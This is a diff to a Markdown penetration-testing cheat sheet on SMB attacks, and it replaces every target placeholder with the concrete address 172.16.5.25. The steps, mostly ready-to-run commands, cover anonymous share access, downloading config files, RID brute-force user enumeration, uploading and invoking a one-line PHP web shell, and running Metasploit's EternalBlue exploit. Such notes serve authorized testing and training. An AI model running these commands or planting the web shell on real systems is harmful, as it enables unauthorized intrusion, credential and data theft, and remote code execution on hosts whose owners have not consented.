@@ -29,7 +29,7 @@ sudo nmap -p 139,445 \
 -oA scans/smb_enum
 
 # CrackMapExec (Fast Overview)
-crackmapexec smb <TARGET_IP> --shares -u '' -p ''
+crackmapexec smb 172.16.5.25 --shares -u '' -p ''
 ```
 
 ## Manual
@@ -38,10 +38,10 @@ crackmapexec smb <TARGET_IP> --shares -u '' -p ''
 
 ```bash
 # List shares anonymously
-smbclient -N -L //<TARGET_IP>
+smbclient -N -L //172.16.5.25
 
 # Connect to a share
-smbclient -N //<TARGET_IP>/<SHARE_NAME>
+smbclient -N //172.16.5.25/<SHARE_NAME>
 ```
 
 > [!CHECK]  
@@ -98,7 +98,7 @@ smbclient -N //<TARGET_IP>/<SHARE_NAME>
 ### CHECK
 
 ```bash
-smbclient -N -L //<TARGET_IP>
+smbclient -N -L //172.16.5.25
 # Output: notes READ,WRITE
 ```
 
@@ -106,7 +106,7 @@ smbclient -N -L //<TARGET_IP>
 
 ```bash
 # Connect and download files
-smbclient -N //<TARGET_IP>/notes
+smbclient -N //172.16.5.25/notes
 smb: \> ls
 smb: \> get config.php
 smb: \> mget *.txt
@@ -127,7 +127,7 @@ Search downloaded files for credentials, API keys, or internal IPs.
 
 ```bash
 # Connect via RPC
-rpcclient -U "" -N <TARGET_IP>
+rpcclient -U "" -N 172.16.5.25
 ```
 
 ### EXPLOIT
@@ -139,7 +139,7 @@ rpcclient $> enumdomusers
 
 # Brute Force RIDs (500-1100)
 for i in $(seq 500 1100); do
-    rpcclient -N -U "" <TARGET_IP> -c "queryuser 0x$(printf '%x\n' $i)" | grep "User Name"
+    rpcclient -N -U "" 172.16.5.25 -c "queryuser 0x$(printf '%x\n' $i)" | grep "User Name"
 done
 ```
 
@@ -157,9 +157,9 @@ Use discovered usernames for **Password Spraying** (see **05_CREDENTIALS**).
 ### CHECK
 
 ```bash
-smbclient -N //<TARGET_IP>/webshare
+smbclient -N //172.16.5.25/webshare
 smb: \> put test.txt
-# Verify via browser: http://<TARGET_IP>/test.txt
+# Verify via browser: http://172.16.5.25/test.txt
 ```
 
 ### EXPLOIT
@@ -167,14 +167,14 @@ smb: \> put test.txt
 ```bash
 # Upload PHP Shell
 echo '<?php system($_GET["cmd"]); ?>' > shell.php
-smbclient -N //<TARGET_IP>/webshare
+smbclient -N //172.16.5.25/webshare
 smb: \> put shell.php
 ```
 
 ### VERIFY
 
 ```bash
-curl "http://<TARGET_IP>/shell.php?cmd=id"
+curl "http://172.16.5.25/shell.php?cmd=id"
 ```
 
 ---
@@ -188,10 +188,10 @@ curl "http://<TARGET_IP>/shell.php?cmd=id"
 
 ```bash
 # EternalBlue (Windows)
-nmap -p 445 --script smb-vuln-ms17-010 <TARGET_IP>
+nmap -p 445 --script smb-vuln-ms17-010 172.16.5.25
 
 # SambaCry (Linux/Samba)
-nmap -p 445 --script smb-vuln-cve2017-7494 <TARGET_IP>
+nmap -p 445 --script smb-vuln-cve2017-7494 172.16.5.25
 ```
 
 ### EXPLOIT
@@ -199,7 +199,7 @@ nmap -p 445 --script smb-vuln-cve2017-7494 <TARGET_IP>
 ```bash
 # Metasploit EternalBlue
 use exploit/windows/smb/ms17_010_eternalblue
-set RHOSTS <TARGET_IP>
+set RHOSTS 172.16.5.25
 exploit
 
 # SambaCry (Requires write access + known path)
@@ -238,7 +238,7 @@ whoami
 > Remove uploaded files from writable shares.
 
 ```bash
-smbclient -N //<TARGET_IP>/webshare
+smbclient -N //172.16.5.25/webshare
 smb: \> del shell.php
 smb: \> del test.txt
 ```
@@ -263,14 +263,14 @@ SMB ENUMERATION
 
 |Goal|Command|
 |---|---|
-|List Shares|`smbclient -N -L //<IP>`|
-|Connect Share|`smbclient -N //<IP>/<SHARE>`|
-|RPC Connect|`rpcclient -U "" -N <IP>`|
+|List Shares|`smbclient -N -L //172.16.5.25`|
+|Connect Share|`smbclient -N //172.16.5.25/<SHARE>`|
+|RPC Connect|`rpcclient -U "" -N 172.16.5.25`|
 |Enum Users|`rpcclient $> enumdomusers`|
 |RID Brute|`for i in {500..1100}; do ... queryuser ...`|
-|CME Shares|`crackmapexec smb <IP> --shares -u '' -p ''`|
-|Enum4Linux|`enum4linux-ng.py -A <IP>`|
-|EternalBlue|`nmap -p 445 --script smb-vuln-ms17-010 <IP>`|
+|CME Shares|`crackmapexec smb 172.16.5.25 --shares -u '' -p ''`|
+|Enum4Linux|`enum4linux-ng.py -A 172.16.5.25`|
+|EternalBlue|`nmap -p 445 --script smb-vuln-ms17-010 172.16.5.25`|
 
 ---
 
